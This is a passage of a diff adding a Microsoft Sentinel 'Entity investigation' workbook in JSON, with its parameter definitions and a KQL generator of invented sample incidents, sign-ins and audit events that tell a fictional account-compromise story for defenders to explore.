@@ -1,0 +1,1448 @@
+{
+  "version": "Notebook/1.0",
+  "items": [
+    {
+      "type": 1,
+      "content": {
+        "json": "# Entity investigation\nActivity, incidents and relationships for an account, device, IP address, file, URL or domain."
+      },
+      "name": "title"
+    },
+    {
+      "type": 9,
+      "content": {
+        "version": "KqlParameterItem/1.0",
+        "crossComponentResources": [
+          "{Workspace}"
+        ],
+        "parameters": [
+          {
+            "id": "cced0350-3b47-5240-8fea-4e1d65ba673d",
+            "version": "KqlParameterItem/1.0",
+            "name": "Home",
+            "type": 5,
+            "isRequired": true,
+            "isHiddenWhenLocked": true,
+            "query": "resources\n| where type =~ 'microsoft.operationalinsights/workspaces'\n| project id\n| take 1",
+            "crossComponentResources": [
+              "value::selected"
+            ],
+            "value": "value::1",
+            "typeSettings": {
+              "resourceTypeFilter": {
+                "microsoft.operationalinsights/workspaces": true
+              },
+              "additionalResourceOptions": [
+                "value::1"
+              ],
+              "showDefault": false
+            },
+            "queryType": 1,
+            "resourceType": "microsoft.resourcegraph/resources"
+          },
+          {
+            "id": "1cf5e048-5b8f-54ee-a961-5a95c73f2958",
+            "version": "KqlParameterItem/1.0",
+            "name": "Workspace",
+            "type": 5,
+            "label": "Workspaces",
+            "description": "Microsoft Sentinel workspaces you can read.",
+            "isRequired": true,
+            "isGlobal": true,
+            "multiSelect": true,
+            "quote": "'",
+            "delimiter": ",",
+            "query": "resources\n| where type =~ 'microsoft.operationsmanagement/solutions' and name startswith 'SecurityInsights('\n| project id = tolower(tostring(properties.workspaceResourceId))\n| union (resources | where id =~ '{Home}' | project id = tolower(id))\n| distinct id\n| project value = id, label = tostring(split(id, '/')[8]), selected = id =~ '{Home}'\n| order by label asc",
+            "crossComponentResources": [
+              "value::all"
+            ],
+            "typeSettings": {
+              "resourceTypeFilter": {
+                "microsoft.operationalinsights/workspaces": true
+              },
+              "additionalResourceOptions": [
+                "value::all"
+              ],
+              "showDefault": false
+            },
+            "queryType": 1,
+            "resourceType": "microsoft.resourcegraph/resources"
+          },
+          {
+            "id": "70b21a07-1ee7-5646-a04e-1b23fb133c83",
+            "version": "KqlParameterItem/1.0",
+            "name": "TimeRange",
+            "type": 4,
+            "label": "Time range",
+            "isRequired": true,
+            "isGlobal": true,
+            "typeSettings": {
+              "selectableValues": [
+                {
+                  "durationMs": 86400000
+                },
+                {
+                  "durationMs": 259200000
+                },
+                {
+                  "durationMs": 604800000
+                },
+                {
+                  "durationMs": 1209600000
+                },
+                {
+                  "durationMs": 2592000000
+                }
+              ],
+              "allowCustom": true
+            },
+            "value": {
+              "durationMs": 1209600000
+            }
+          },
+          {
+            "id": "8dc9f0b7-15f3-519a-86e8-23312c903ea0",
+            "version": "KqlParameterItem/1.0",
+            "name": "Tables",
+            "type": 2,
+            "label": "Tables",
+            "description": "Logs to search. Clear large tables for faster queries.",
+            "isRequired": true,
+            "multiSelect": true,
+            "quote": "",
+            "delimiter": ",",
+            "typeSettings": {
+              "additionalResourceOptions": [
+                "value::all"
+              ],
+              "showDefault": false
+            },
+            "jsonData": "[{\"value\": \"SignIns(From, To)\", \"label\": \"Sign-ins\"}, {\"value\": \"Directory(From, To)\", \"label\": \"Entra ID changes\"}, {\"value\": \"Office(From, To)\", \"label\": \"Microsoft 365 audit\"}, {\"value\": \"Azure(From, To)\", \"label\": \"Azure activity\"}, {\"value\": \"Mail(From, To)\", \"label\": \"Email\"}, {\"value\": \"Clicks(From, To)\", \"label\": \"URL clicks\"}, {\"value\": \"Processes(From, To)\", \"label\": \"Device processes\"}, {\"value\": \"Network(From, To)\", \"label\": \"Device network\"}, {\"value\": \"Files(From, To)\", \"label\": \"Device files\"}, {\"value\": \"Logons(From, To)\", \"label\": \"Device logons\"}, {\"value\": \"Domain(From, To)\", \"label\": \"Active Directory\"}, {\"value\": \"CloudApps(From, To)\", \"label\": \"Cloud apps\"}, {\"value\": \"Firewall(From, To)\", \"label\": \"Firewalls and proxies\"}]",
+            "value": [
+              "value::all"
+            ]
+          },
+          {
+            "id": "fb4e9199-723f-5d29-a7a1-e732f6506d25",
+            "version": "KqlParameterItem/1.0",
+            "name": "TimeZone",
+            "type": 2,
+            "label": "Time zone",
+            "description": "Used for formatted times and hour-of-day calculations.",
+            "isRequired": true,
+            "typeSettings": {
+              "additionalResourceOptions": [],
+              "showDefault": false
+            },
+            "jsonData": "[{\"value\": \"UTC\", \"label\": \"UTC\"}, {\"value\": \"Europe/London\", \"label\": \"London\"}, {\"value\": \"Europe/Dublin\", \"label\": \"Dublin\"}, {\"value\": \"Europe/Paris\", \"label\": \"Paris, Berlin, Madrid\"}, {\"value\": \"Europe/Helsinki\", \"label\": \"Helsinki, Kyiv\"}, {\"value\": \"Asia/Dubai\", \"label\": \"Dubai\"}, {\"value\": \"Asia/Kolkata\", \"label\": \"India\"}, {\"value\": \"Asia/Singapore\", \"label\": \"Singapore\"}, {\"value\": \"Asia/Tokyo\", \"label\": \"Tokyo\"}, {\"value\": \"Australia/Sydney\", \"label\": \"Sydney\"}, {\"value\": \"America/New_York\", \"label\": \"New York\"}, {\"value\": \"America/Chicago\", \"label\": \"Chicago\"}, {\"value\": \"America/Denver\", \"label\": \"Denver\"}, {\"value\": \"America/Los_Angeles\", \"label\": \"Los Angeles\"}, {\"value\": \"America/Sao_Paulo\", \"label\": \"São Paulo\"}]",
+            "value": "UTC"
+          },
+          {
+            "id": "3f5c7572-eaf1-598d-8138-610c8de9d5db",
+            "version": "KqlParameterItem/1.0",
+            "name": "Data",
+            "type": 10,
+            "label": "Data",
+            "description": "Live queries the workspace. Sample shows built-in data for an invented company.",
+            "isRequired": true,
+            "isGlobal": true,
+            "typeSettings": {
+              "additionalResourceOptions": [],
+              "showDefault": false
+            },
+            "jsonData": "[{\"value\": \"live\", \"label\": \"Live\"}, {\"value\": \"sample\", \"label\": \"Sample\"}]",
+            "value": "live"
+          },
+          {
+            "id": "b6686fb0-01c7-5aa0-a7b5-88f2c1e0206f",
+            "version": "KqlParameterItem/1.0",
+            "name": "Help",
+            "type": 10,
+            "label": "Help",
+            "isRequired": true,
+            "typeSettings": {
+              "additionalResourceOptions": [],
+              "showDefault": false
+            },
+            "jsonData": "[{\"value\": \"off\", \"label\": \"Off\"}, {\"value\": \"on\", \"label\": \"On\"}]",
+            "value": "off"
+          },
+          {
+            "id": "d78ae36e-7b6b-5ead-8720-8fd36191bc10",
+            "version": "KqlParameterItem/1.0",
+            "name": "Source",
+            "type": 1,
+            "isRequired": true,
+            "isHiddenWhenLocked": true,
+            "criteriaData": [
+              {
+                "criteriaContext": {
+                  "leftOperand": "Data",
+                  "operator": "==",
+                  "rightValType": "static",
+                  "rightVal": "sample",
+                  "resultValType": "static",
+                  "resultVal": "let IsSample = true;\nlet T0 = bin(now(), 15m);\nlet Took = (d:timespan) { case(isnull(d), \"\", d < 1m, \"< 1 min\", d < 1h, strcat(toint(d / 1m), \" min\"), d < 1d, strcat(toint(d / 1h), \" h\", iff(d % 1h < 1m, \"\", strcat(\" \", toint((d % 1h) / 1m), \" min\"))), strcat(toint(d / 1d), \" d\", iff(d % 1d < 1h, \"\", strcat(\" \", toint((d % 1d) / 1h), \" h\")))) };\nlet Pad = (n:long) { substring(strcat(\"00\", n), strlen(strcat(\"00\", n)) - 3) };\nlet Thousands = (n:long) { case(n < 1000, tostring(n), n < 1000000, strcat(n / 1000, \",\", Pad(n % 1000)), strcat(n / 1000000, \",\", Pad(n / 1000 % 1000), \",\", Pad(n % 1000))) };\nlet Clock = (t:datetime) { format_datetime(datetime_utc_to_local(t, Zone), \"HH:mm\") };\nlet Day = (t:datetime) { strcat(dynamic([\"Sun\",\"Mon\",\"Tue\",\"Wed\",\"Thu\",\"Fri\",\"Sat\"])[toint(dayofweek(datetime_utc_to_local(t, Zone)) / 1d)], \" \", dayofmonth(datetime_utc_to_local(t, Zone)), \" \", dynamic([\"Jan\",\"Feb\",\"Mar\",\"Apr\",\"May\",\"Jun\",\"Jul\",\"Aug\",\"Sep\",\"Oct\",\"Nov\",\"Dec\"])[monthofyear(datetime_utc_to_local(t, Zone)) - 1]) };\nlet Some = (n:long, one:string, many:string) { strcat(n, \" \", iff(n == 1, one, many)) };\nlet Both = (a:string, b:string) { case(isempty(a), b, isempty(b), a, strcat(a, \". \", b)) };\nlet OwnerOf = (o:dynamic) { coalesce(tostring(o.assignedTo), tostring(o.userPrincipalName), tostring(o.email)) };\nlet SampleRules = datatable(Lo:int, Hi:int, Detection:string, Level:string, Tactic:string, Technique:string, Product:string, Tp:int, Bp:int, Fp:int, Minutes:int, NoisyAccount:string, NoisyHost:string, NoisyIp:string, Share:int, Kinds:string)[\n    0, 240, \"Rare process on a server\", \"Low\", \"Execution\", \"T1059\", \"Azure Sentinel\", 0, 80, 18, 12, \"svc-backup\", \"BKP-01\", \"\", 84, \"account,host\",\n    240, 420, \"Impossible travel\", \"Medium\", \"InitialAccess\", \"T1078\", \"Azure Sentinel\", 2, 34, 60, 21, \"liam.walsh\", \"\", \"192.0.2.44\", 62, \"account,ip\",\n    420, 540, \"Brute force against RDP\", \"Low\", \"CredentialAccess\", \"T1110\", \"Azure Sentinel\", 1, 72, 25, 9, \"svc-scan\", \"SCAN-01\", \"10.20.0.50\", 90, \"account,host,ip\",\n    540, 620, \"Password spray against many accounts\", \"Medium\", \"CredentialAccess\", \"T1110.003\", \"Azure Sentinel\", 20, 22, 42, 31, \"\", \"\", \"\", 0, \"account,ip\",\n    620, 710, \"Sign-in from a country new to the user\", \"Medium\", \"InitialAccess\", \"T1078.004\", \"Azure Sentinel\", 11, 62, 21, 25, \"\", \"\", \"\", 0, \"account,ip\",\n    710, 750, \"Inbox rule hides or forwards mail\", \"Medium\", \"Collection\", \"T1114.003\", \"Azure Sentinel\", 42, 42, 10, 38, \"\", \"\", \"\", 0, \"account\",\n    750, 820, \"Mass download from SharePoint\", \"Medium\", \"Exfiltration\", \"T1567\", \"Azure Sentinel\", 9, 76, 12, 33, \"omar.haddad\", \"\", \"\", 44, \"account,ip\",\n    820, 865, \"Connection to a known bad address\", \"High\", \"CommandAndControl\", \"T1071\", \"Azure Sentinel\", 28, 10, 58, 41, \"\", \"\", \"198.51.100.80\", 35, \"host,ip\",\n    865, 895, \"Privileged role assigned outside PIM\", \"High\", \"PrivilegeEscalation\", \"T1098\", \"Azure Sentinel\", 13, 82, 3, 27, \"tom.reyes\", \"\", \"\", 55, \"account\",\n    895, 920, \"MFA method added after a risky sign-in\", \"Medium\", \"Persistence\", \"T1556.006\", \"Azure Sentinel\", 48, 42, 6, 45, \"\", \"\", \"\", 0, \"account,ip\",\n    920, 980, \"Malware blocked on a device\", \"Medium\", \"Execution\", \"T1204.002\", \"Microsoft Defender for Endpoint\", 64, 18, 15, 18, \"\", \"\", \"\", 0, \"account,host\",\n    980, 1000, \"New local administrator on a device\", \"Medium\", \"PrivilegeEscalation\", \"T1136.001\", \"Azure Sentinel\", 10, 84, 4, 16, \"\", \"\", \"\", 0, \"account,host\"\n];\n\nlet SampleFirst = dynamic([\"aisha\",\"ben\",\"carla\",\"dario\",\"emma\",\"felix\",\"grace\",\"hugo\",\"iris\",\"jack\",\"kira\",\"leon\",\"mina\",\"nils\",\"olga\",\"pavel\",\"rosa\",\"sami\",\"tara\",\"yuri\"]);\nlet SampleLast = dynamic([\"adams\",\"baker\",\"castro\",\"dubois\",\"evans\",\"fischer\",\"gupta\",\"hansen\",\"ito\",\"jensen\",\"kovacs\",\"larsen\",\"moreau\",\"nunez\",\"okafor\",\"patel\",\"quinn\",\"rivera\",\"singh\",\"turner\"]);\nlet SampleAnalysts = dynamic([\"amelia.stone\",\"jonas.berg\",\"noor.malik\",\"diego.luna\"]);\nlet SamplePerson = (N:long) { strcat(SampleFirst[toint(N % 20)], \".\", SampleLast[toint((N * 7 + N / 20) % 20)]) };\n\n// One attack in seven incidents, each closed or missed on its own, and a smaller one that was handled.\nlet SampleStory = datatable(Hours:real, Detection:string, Level:string, Tactic:string, Technique:string, Product:string, State:string, Verdict:string, Why:string, Note:string, Who:string, E:dynamic)[\n    201.3, \"Password spray against many accounts\", \"Medium\", \"CredentialAccess\", \"T1110.003\", \"Azure Sentinel\", \"Closed\", \"Undetermined\", \"\", \"Stopped by itself, no success seen in the first hour.\", \"noor.malik\", dynamic([\"account:maya.chen\",\"account:tom.reyes\",\"account:hana.sato\",\"ip:203.0.113.77\"]),\n    178.2, \"Sign-in from a country new to the user\", \"Medium\", \"InitialAccess\", \"T1078.004\", \"Azure Sentinel\", \"Closed\", \"BenignPositive\", \"SuspiciousButExpected\", \"User travels often.\", \"jonas.berg\", dynamic([\"account:maya.chen\",\"ip:203.0.113.77\"]),\n    177.6, \"MFA method added after a risky sign-in\", \"Medium\", \"Persistence\", \"T1556.006\", \"Azure Sentinel\", \"Closed\", \"FalsePositive\", \"InaccurateData\", \"The help desk resets methods every day.\", \"amelia.stone\", dynamic([\"account:maya.chen\",\"ip:203.0.113.77\"]),\n    130.4, \"Inbox rule hides or forwards mail\", \"Medium\", \"Collection\", \"T1114.003\", \"Azure Sentinel\", \"Closed\", \"BenignPositive\", \"SuspiciousButExpected\", \"Looks like a newsletter rule.\", \"diego.luna\", dynamic([\"account:maya.chen\",\"mailbox:maya.chen@example.com\"]),\n    46.8, \"Mass download from SharePoint\", \"Medium\", \"Exfiltration\", \"T1567\", \"Azure Sentinel\", \"New\", \"\", \"\", \"\", \"\", dynamic([\"account:maya.chen\",\"ip:203.0.113.77\",\"file:Payroll-2026.xlsx\"]),\n    20.9, \"Rare process on a server\", \"Low\", \"Execution\", \"T1059\", \"Azure Sentinel\", \"Closed\", \"BenignPositive\", \"SuspiciousButExpected\", \"Usual backup noise.\", \"jonas.berg\", dynamic([\"account:maya.chen\",\"host:FIN-SQL-02\"]),\n    4.6, \"Connection to a known bad address\", \"High\", \"CommandAndControl\", \"T1071\", \"Azure Sentinel\", \"New\", \"\", \"\", \"\", \"\", dynamic([\"host:FIN-SQL-02\",\"ip:198.51.100.23\"]),\n    62.1, \"Phishing link opened\", \"Medium\", \"InitialAccess\", \"T1566.002\", \"Microsoft Defender for Office 365\", \"Closed\", \"TruePositive\", \"SuspiciousActivity\", \"Link blocked for everyone, password reset.\", \"amelia.stone\", dynamic([\"account:priya.nair\",\"host:HR-LT-203\",\"url:https://login.example.net/verify\"]),\n    61.8, \"Malware blocked on a device\", \"Medium\", \"Execution\", \"T1204.002\", \"Microsoft Defender for Endpoint\", \"Closed\", \"TruePositive\", \"SuspiciousActivity\", \"Cleaned and scanned.\", \"amelia.stone\", dynamic([\"account:priya.nair\",\"host:HR-LT-203\"]),\n    2.2, \"Privileged role assigned outside PIM\", \"High\", \"PrivilegeEscalation\", \"T1098\", \"Azure Sentinel\", \"Active\", \"\", \"\", \"Asked the owner to confirm the change.\", \"amelia.stone\", dynamic([\"account:tom.reyes\"])\n];\nlet SampleIncidents = materialize(\n    range N from 1 to 1500 step 1\n    | extend Pick = toint(hash(strcat(\"rule\", N), 1000)), Day = toint(hash(strcat(\"day\", N), 91)), H = toint(hash(strcat(\"hour\", N), 100)), V = toint(hash(strcat(\"verdict\", N), 100)), S = toint(hash(strcat(\"state\", N), 100)), J = toint(hash(strcat(\"minute\", N), 60)), X = toint(hash(strcat(\"entity\", N), 100)), Key = 1\n    | join kind=inner (SampleRules | extend Key = 1) on Key\n    | where Pick >= Lo and Pick < Hi\n    | extend Hour = case(Detection == \"Rare process on a server\" and H < 70, 2, H < 72, 8 + H % 10, H % 24)\n    | extend Created = startofday(T0) - Day * 1d + Hour * 1h + J * 1m\n    | where Created < T0 and not(dayofweek(Created) in (0d, 6d) and X % 5 > 1)\n    | extend Wait = case(Hour between (8 .. 17), 6.0 + J % 40, Hour between (18 .. 22), 40.0 + J * 2, 140.0 + J * 5) * case(Level == \"High\", 0.4, Level == \"Medium\", 1.0, 2.2)\n    | extend Touched = Created + Wait * 1m\n    | extend Closed = Touched + Minutes * (0.5 + J / 40.0) * 1m + iff(S < 4, 12d, 0d)\n    | extend State = case(Touched > T0, \"New\", Closed > T0, \"Active\", \"Closed\")\n    | extend Verdict = case(State != \"Closed\", \"\", V < Tp, \"TruePositive\", V < Tp + Bp, \"BenignPositive\", V < Tp + Bp + Fp, \"FalsePositive\", \"Undetermined\")\n    | extend Why = case(Verdict == \"TruePositive\", \"SuspiciousActivity\", Verdict == \"BenignPositive\", \"SuspiciousButExpected\", Verdict == \"FalsePositive\", iff(V % 3 == 0, \"InaccurateData\", \"IncorrectAlertLogic\"), \"\")\n    | extend Who = iff(State == \"New\", \"\", tostring(SampleAnalysts[toint(hash(strcat(\"analyst\", N), 4))]))\n    | extend Note = case(State != \"Closed\" or V % 4 == 0, \"\", Verdict == \"FalsePositive\", \"Not what the rule is looking for.\", Verdict == \"BenignPositive\", \"Known activity.\", Verdict == \"TruePositive\", \"Contained.\", \"\")\n    | extend Account = iff(X < Share and isnotempty(NoisyAccount), NoisyAccount, SamplePerson(hash(strcat(\"who\", N), 120)))\n    | extend Host = iff(X < Share and isnotempty(NoisyHost), NoisyHost, iff(N % 3 == 0, strcat(\"SRV-\", 100 + N % 40), strcat(\"LT-\", 1000 + hash(strcat(\"who\", N), 120))))\n    | extend Ip = iff(X < Share and isnotempty(NoisyIp), NoisyIp, strcat(\"198.18.\", hash(strcat(\"a\", N), 250), \".\", hash(strcat(\"b\", N), 250)))\n    | extend E = array_concat(iff(Kinds has \"account\", pack_array(strcat(\"account:\", Account)), dynamic([])), iff(Kinds has \"host\", pack_array(strcat(\"host:\", Host)), dynamic([])), iff(Kinds has \"ip\", pack_array(strcat(\"ip:\", Ip)), dynamic([])))\n    | project Id = strcat(\"sample-\", N), Created, Touched, Closed, Detection, Level, Tactic, Technique, Product, State, Verdict, Why, Note, Who, E\n    | union (SampleStory\n        | extend Id = strcat(\"story-\", toint(Hours * 10)), Created = T0 - Hours * 1h\n        | extend Touched = Created + 38m, Closed = Created + 71m\n        | project Id, Created, Touched, Closed, Detection, Level, Tactic, Technique, Product, State, Verdict, Why, Note, Who, E)\n    | sort by Created asc\n    | extend Number = toint(4000 + row_number()));\nlet SecurityIncident = SampleIncidents\n    | extend LastModifiedTime = case(State == \"Closed\", Closed, State == \"Active\", Touched, Created)\n    | project TimeGenerated = LastModifiedTime, IncidentName = Id, IncidentNumber = Number, Title = Detection, Description = \"\", Severity = Level, Status = State, Classification = Verdict, ClassificationReason = Why, ClassificationComment = iff(State == \"Closed\", Note, \"\"), Owner = iff(isempty(Who), dynamic({\"assignedTo\": null, \"userPrincipalName\": null}), bag_pack(\"assignedTo\", Who, \"userPrincipalName\", strcat(Who, \"@example.com\"))), ProviderName = \"Azure Sentinel\", FirstModifiedTime = iff(State == \"New\", datetime(null), Touched), LastModifiedTime, CreatedTime = Created, ClosedTime = iff(State == \"Closed\", Closed, datetime(null)), RelatedAnalyticRuleIds = pack_array(Detection), AlertIds = pack_array(strcat(\"alert-\", Id)), Comments = iff(State == \"Active\" and isnotempty(Note), pack_array(bag_pack(\"message\", Note, \"author\", bag_pack(\"name\", Who), \"createdTimeUtc\", Touched)), dynamic([])), Labels = dynamic([]), IncidentUrl = \"\", AdditionalData = bag_pack(\"tactics\", pack_array(Tactic), \"techniques\", pack_array(Technique), \"alertsCount\", 1, \"alertProductNames\", pack_array(Product)), ModifiedBy = iff(isempty(Who), \"Incident created from alert\", strcat(Who, \"@example.com\"));\nlet SecurityAlert = SampleIncidents\n    | mv-expand Item = E to typeof(string)\n    | extend Kind = tostring(split(Item, \":\")[0]), Value = substring(Item, indexof(Item, \":\") + 1)\n    | extend Entity = case(\n        Kind == \"account\", bag_pack(\"Type\", \"account\", \"Name\", Value, \"UPNSuffix\", \"example.com\"),\n        Kind == \"ip\", bag_pack(\"Type\", \"ip\", \"Address\", Value),\n        Kind == \"host\", bag_pack(\"Type\", \"host\", \"HostName\", Value),\n        Kind == \"mailbox\", bag_pack(\"Type\", \"mailbox\", \"MailboxPrimaryAddress\", Value),\n        Kind == \"url\", bag_pack(\"Type\", \"url\", \"Url\", Value),\n        bag_pack(\"Type\", \"file\", \"Name\", Value))\n    | summarize Entities = tostring(make_list(Entity)), arg_max(Created, Detection, Level, Tactic, Technique, Product) by Id\n    | project TimeGenerated = Created + 2m, StartTime = Created - 9m, SystemAlertId = strcat(\"alert-\", Id), AlertName = Detection, DisplayName = Detection, AlertSeverity = Level, Description = \"\", ProductName = Product, ProviderName = iff(Product == \"Azure Sentinel\", \"ASI Scheduled Alerts\", \"MDATP\"), Tactics = Tactic, Techniques = tostring(pack_array(Technique)), Entities, ExtendedProperties = tostring(bag_pack(\"Analytic Rule Name\", Detection)), Status = \"New\";\nlet SamplePeople = materialize(\n    range N from 0 to 119 step 1\n    | project N, Alias = SamplePerson(N), Department = tostring(dynamic([\"Finance\",\"Sales\",\"Engineering\",\"Operations\",\"Legal\",\"Marketing\",\"Support\"])[toint(N % 7)]), Job = tostring(dynamic([\"Analyst\",\"Manager\",\"Specialist\",\"Lead\",\"Coordinator\"])[toint(N % 5)]), Laptop = strcat(\"LT-\", 1000 + N), Home = strcat(\"198.18.\", N, \".\", 10 + N % 40), Country = case(N % 11 == 0, \"DE\", N % 13 == 0, \"FR\", \"GB\")\n    | union (datatable(N:long, Alias:string, Department:string, Job:string, Laptop:string, Home:string, Country:string)[\n        200, \"maya.chen\", \"Finance\", \"Payroll analyst\", \"FIN-LT-014\", \"198.18.200.12\", \"GB\",\n        201, \"priya.nair\", \"HR\", \"HR adviser\", \"HR-LT-203\", \"198.18.201.12\", \"GB\",\n        202, \"tom.reyes\", \"IT\", \"Platform engineer\", \"IT-LT-007\", \"198.18.202.12\", \"GB\",\n        203, \"omar.haddad\", \"Engineering\", \"Data engineer\", \"ENG-LT-118\", \"198.18.203.12\", \"GB\",\n        204, \"liam.walsh\", \"Sales\", \"Account director\", \"SAL-LT-031\", \"198.18.204.12\", \"GB\",\n        205, \"hana.sato\", \"Legal\", \"Counsel\", \"LEG-LT-009\", \"198.18.205.12\", \"GB\"])\n    | extend Upn = strcat(Alias, \"@example.com\"));\nlet SigninLogs = materialize(\n    union\n    (SamplePeople\n        | mv-expand Day = range(0, 30) to typeof(int)\n        | mv-expand Slot = dynamic([8, 13]) to typeof(int)\n        | extend Seed = hash(strcat(Alias, Day, Slot), 1000)\n        | extend TimeGenerated = startofday(T0) - Day * 1d + Slot * 1h + (Seed % 90) * 1m\n        | where dayofweek(TimeGenerated) !in (0d, 6d)\n        | extend Travel = Alias == \"liam.walsh\" and Seed % 3 == 0\n        | project TimeGenerated, Upn, IPAddress = iff(Travel, \"192.0.2.44\", iff(Seed % 5 < 3, \"192.0.2.10\", Home)), Location = iff(Travel, \"US\", Country), AppDisplayName = tostring(dynamic([\"Microsoft Teams\",\"Office 365 Exchange Online\",\"SharePoint Online\",\"Microsoft 365 app\"])[toint(Seed % 4)]), ResultType = case(Seed % 40 == 7, \"50126\", Seed % 97 == 3, \"50074\", \"0\"), Client = \"Browser\", Risk = \"none\", Os = iff(Seed % 9 == 0, \"iOS\", \"Windows 11\"), Device = Laptop, Managed = true, Agent = \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) Edg/143.0\"),\n    (SamplePeople\n        | where N % 3 == 0 or Alias in (\"maya.chen\", \"tom.reyes\", \"hana.sato\")\n        | mv-expand Try = dynamic([0, 1]) to typeof(int)\n        | extend TimeGenerated = T0 - 201.3h + (hash(strcat(Alias, Try), 40)) * 1m\n        | project TimeGenerated, Upn, IPAddress = \"203.0.113.77\", Location = \"NL\", AppDisplayName = \"Office 365 Exchange Online\", ResultType = \"50126\", Client = \"Other clients\", Risk = \"none\", Os = \"Linux\", Device = \"\", Managed = false, Agent = \"python-requests/2.32\"),\n    (SamplePeople\n        | where N % 4 == 1\n        | extend TimeGenerated = T0 - 400h + N * 1m\n        | project TimeGenerated, Upn, IPAddress = \"198.51.100.201\", Location = \"BR\", AppDisplayName = \"Azure Active Directory PowerShell\", ResultType = iff(N % 8 == 1, \"50053\", \"50126\"), Client = \"Other clients\", Risk = \"none\", Os = \"\", Device = \"\", Managed = false, Agent = \"python-requests/2.32\"),\n    (datatable(Hours:real, Alias:string, Ip:string, Location:string, App:string, ResultType:string, Risk:string)[\n        178.45, \"maya.chen\", \"203.0.113.77\", \"NL\", \"Office 365 Exchange Online\", \"500121\", \"medium\",\n        178.42, \"maya.chen\", \"203.0.113.77\", \"NL\", \"Office 365 Exchange Online\", \"500121\", \"medium\",\n        178.38, \"maya.chen\", \"203.0.113.77\", \"NL\", \"Office 365 Exchange Online\", \"500121\", \"medium\",\n        178.33, \"maya.chen\", \"203.0.113.77\", \"NL\", \"Office 365 Exchange Online\", \"500121\", \"medium\",\n        178.2, \"maya.chen\", \"203.0.113.77\", \"NL\", \"Office 365 Exchange Online\", \"0\", \"high\",\n        177.7, \"maya.chen\", \"203.0.113.77\", \"NL\", \"My Signins\", \"0\", \"medium\",\n        130.6, \"maya.chen\", \"203.0.113.77\", \"NL\", \"Office 365 Exchange Online\", \"0\", \"medium\",\n        47.1, \"maya.chen\", \"203.0.113.77\", \"NL\", \"SharePoint Online\", \"0\", \"medium\",\n        21.4, \"maya.chen\", \"203.0.113.77\", \"NL\", \"Azure VPN\", \"0\", \"medium\",\n        2.9, \"tom.reyes\", \"203.0.113.77\", \"NL\", \"Azure Portal\", \"0\", \"high\",\n        62.0, \"priya.nair\", \"198.51.100.140\", \"RO\", \"Office 365 Exchange Online\", \"53003\", \"medium\",\n        61.9, \"priya.nair\", \"198.51.100.140\", \"RO\", \"Office 365 Exchange Online\", \"53003\", \"medium\",\n        262.0, \"omar.haddad\", \"198.18.90.4\", \"ES\", \"Microsoft Teams\", \"0\", \"low\",\n        261.0, \"omar.haddad\", \"198.18.90.4\", \"ES\", \"SharePoint Online\", \"0\", \"low\"\n        ]\n        | project TimeGenerated = T0 - Hours * 1h, Upn = strcat(Alias, \"@example.com\"), IPAddress = Ip, Location, AppDisplayName = App, ResultType, Client = \"Browser\", Risk, Os = \"Windows 10\", Device = \"\", Managed = false, Agent = \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/139.0\")\n    | where TimeGenerated < T0\n    | project TimeGenerated, UserPrincipalName = Upn, UserDisplayName = Upn, UserId = Upn, IPAddress, AppDisplayName, ClientAppUsed = Client, ResultType, ResultDescription = case(ResultType == \"0\", \"\", ResultType == \"50126\", \"Invalid username or password.\", ResultType == \"500121\", \"Authentication failed during strong authentication request.\", ResultType == \"53003\", \"Access has been blocked by Conditional Access policies.\", ResultType == \"50053\", \"The account is locked.\", \"Strong authentication is required.\"), Location, LocationDetails = bag_pack(\"countryOrRegion\", Location), DeviceDetail = bag_pack(\"displayName\", Device, \"operatingSystem\", Os, \"isManaged\", Managed), RiskLevelDuringSignIn = Risk, AuthenticationRequirement = \"multiFactorAuthentication\", ConditionalAccessStatus = iff(ResultType == \"53003\", \"failure\", \"success\"), UserAgent = Agent, AutonomousSystemNumber = iff(IPAddress startswith \"203.0.113.\", \"64500\", \"64496\"));\nlet AuditLogs = materialize(\n    union\n    (SamplePeople\n        | where N < 120 and N % 2 == 0\n        | extend TimeGenerated = T0 - (hash(strcat(\"audit\", Alias), 700)) * 1h, OperationName = tostring(dynamic([\"User registered security info\",\"Reset password (self-service)\",\"Register device\",\"Add member to group\"])[toint(hash(strcat(\"op\", Alias), 4))])\n        | project TimeGenerated, OperationName, Category = \"UserManagement\", Actor = Upn, Ip = Home, Target = Upn, Extra = \"\"),\n    (datatable(Hours:real, OperationName:string, Category:string, Alias:string, Ip:string, Target:string, Extra:string)[\n        177.6, \"User registered security info\", \"UserManagement\", \"maya.chen\", \"203.0.113.77\", \"maya.chen@example.com\", \"Authenticator app\",\n        176.9, \"Consent to application\", \"ApplicationManagement\", \"maya.chen\", \"203.0.113.77\", \"Mail Backup Pro\", \"Mail.ReadWrite Mail.Send offline_access\",\n        2.2, \"Add member to role\", \"RoleManagement\", \"tom.reyes\", \"203.0.113.77\", \"svc-report@example.com\", \"Global Administrator\",\n        2.6, \"Add service principal credentials\", \"ApplicationManagement\", \"tom.reyes\", \"203.0.113.77\", \"Reporting connector\", \"Client secret\",\n        26.0, \"Add member to role\", \"RoleManagement\", \"tom.reyes\", \"198.18.202.12\", \"hugo.dubois@example.com\", \"Security Reader\",\n        75.0, \"Add conditional access policy\", \"Policy\", \"tom.reyes\", \"198.18.202.12\", \"Block legacy authentication\", \"\",\n        99.0, \"Update conditional access policy\", \"Policy\", \"tom.reyes\", \"198.18.202.12\", \"Require MFA for all users\", \"excludeGroups\"\n        ]\n        | project TimeGenerated = T0 - Hours * 1h, OperationName, Category, Actor = strcat(Alias, \"@example.com\"), Ip, Target, Extra)\n    | project TimeGenerated, OperationName, Category, Result = \"success\", InitiatedBy = bag_pack(\"user\", bag_pack(\"userPrincipalName\", Actor, \"ipAddress\", Ip)), TargetResources = pack_array(bag_pack(\"userPrincipalName\", iff(Target has \"@\", Target, \"\"), \"displayName\", Target, \"modifiedProperties\", iff(OperationName has \"role\", pack_array(bag_pack(\"displayName\", \"Role.DisplayName\", \"newValue\", strcat(\"\\\"\", Extra, \"\\\"\"))), iff(OperationName startswith \"Consent\", pack_array(bag_pack(\"displayName\", \"ConsentAction.Permissions\", \"newValue\", Extra)), dynamic([]))))), AdditionalDetails = pack_array(bag_pack(\"key\", \"Detail\", \"value\", Extra)), CorrelationId = \"\");\nlet OfficeActivity = materialize(\n    union\n    (SamplePeople\n        | mv-expand Day = range(0, 30) to typeof(int)\n        | mv-expand Slot = dynamic([9, 11, 15]) to typeof(int)\n        | extend Seed = hash(strcat(\"file\", Alias, Day, Slot), 1000)\n        | extend TimeGenerated = startofday(T0) - Day * 1d + Slot * 1h + 